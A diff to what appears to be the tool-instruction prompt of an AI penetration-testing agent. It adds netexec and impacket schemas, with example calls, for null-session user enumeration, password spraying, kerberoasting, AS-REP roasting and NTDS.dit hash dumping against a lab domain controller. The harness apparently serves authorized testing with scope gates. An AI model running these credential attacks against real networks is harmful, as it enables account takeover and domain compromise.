@@ -433,6 +433,35 @@ gdb_session: params = {"operation":"<open|send|close|list>", "session_id":"<uuid
             "rationale":"run binary with crafted input to trigger break",
             "params":{"operation":"send","session_id":"<from prior>","command":"run < /tmp/payload"}}
 
+netexec: params = {"protocol":"smb|ldap|winrm","action":"auth-check|shares|users|groups|kerberoast","targets":["10.20.0.10"],"username":"...","password":"..."}
+  - REQUIRED: top-level target (single IPv4). REQUIRED: params.protocol. REQUIRED: params.action.
+  - REQUIRED: params.targets (LIST of host strings; MUST include the top-level target). Most calls have a single-element list.
+  - For unauthenticated user enum: action="users" with NO username/password (null session).
+  - For password spray: action="auth-check" with username + password (single credential per call).
+  - NEVER a CIDR in target OR params.targets (the gate refuses CIDR).
+  Example: {"tool":"netexec","target":"10.20.0.10","action":"discovery",
+            "rationale":"enumerate AD users via null SMB session",
+            "params":{"protocol":"smb","action":"users","targets":["10.20.0.10"]}}
+  Example: {"tool":"netexec","target":"10.20.0.10","action":"discovery",
+            "rationale":"verify svc_sql:Summer2025! credential",
+            "params":{"protocol":"smb","action":"auth-check","targets":["10.20.0.10"],"username":"svc_sql","password":"Summer2025!"}}
+
+impacket: params = {"action":"kerberoast|asreproast|secretsdump-ntds","domain":"example.local","username":"...","password":"...","no_pass":true/false,"target_user":"..."}
+  - REQUIRED: params.action, params.domain, params.username (ALWAYS, no matter the action).
+  - action=asreproast: username = the no-preauth target user (e.g. "bob"), no_pass=true,
+    NO password. Without no_pass, the wrapper expects a valid cred for LDAP-side enum.
+  - action=kerberoast: username + password = a valid domain user. Wrapper enumerates
+    SPN-enabled accounts (svc_sql, svc_web) and requests TGS hashes.
+  - action=secretsdump-ntds: DA-level cred required; extracts NTDS.dit hashes via DRSUAPI.
+  - target is the DC IPv4 (10.20.0.10). NEVER a username as target.
+  - target_user (optional) narrows asreproast or kerberoast to one principal.
+  Example: {"tool":"impacket","target":"10.20.0.10","action":"discovery",
+            "rationale":"AS-REP roast bob (DoesNotRequirePreAuth)",
+            "params":{"action":"asreproast","domain":"example.local","username":"bob","no_pass":true}}
+  Example: {"tool":"impacket","target":"10.20.0.10","action":"discovery",
+            "rationale":"Kerberoast SPN accounts with svc_sql cred",
+            "params":{"action":"kerberoast","domain":"example.local","username":"svc_sql","password":"Summer2025!"}}
+
 === ACTIONS PER CATEGORY ===
 Recon (nmap/httpx/subfinder/gowitness): use action=scan or discovery.
 Vuln-scan (nuclei/ffuf): use action=scan.
